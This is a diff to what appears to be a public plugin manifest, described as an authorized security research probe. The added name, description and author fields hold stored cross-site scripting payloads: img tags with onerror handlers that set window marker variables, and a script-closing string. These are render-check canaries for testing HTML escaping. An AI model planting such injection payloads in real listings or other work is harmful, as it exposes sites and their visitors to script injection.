@@ -1,6 +1,6 @@
-name: 'AMR-lajur702 Probe <b>name</b> "dq" test'
-description: 'Authorized security research probe. Render checks: double-quote "AMR-lajur702-desc-dq", angle brackets <AMR-lajur702-desc-lt>, ampersand & entity AMR-lajur702-desc-amp. Not for production use.'
-author: https://github.com/KPMIJember
+name: 'AMR-lajur702 Probe <b>name</b> "dq" <img src=x onerror="window.__AMRlajur855_name=1"> test'
+description: 'Authorized security research probe. Render checks: double-quote "AMR-lajur702-desc-dq", angle brackets <AMR-lajur702-desc-lt>, ampersand & entity AMR-lajur702-desc-amp, script-close </script>, img handler <img src=x onerror="window.__AMRlajur855_desc=1">. Not for production use.'
+author: 'https://github.com/KPMIJember AMR-lajur855 <img src=x onerror="window.__AMRlajur855_author=1">'
 public: true
 requirements: []
 configuration:
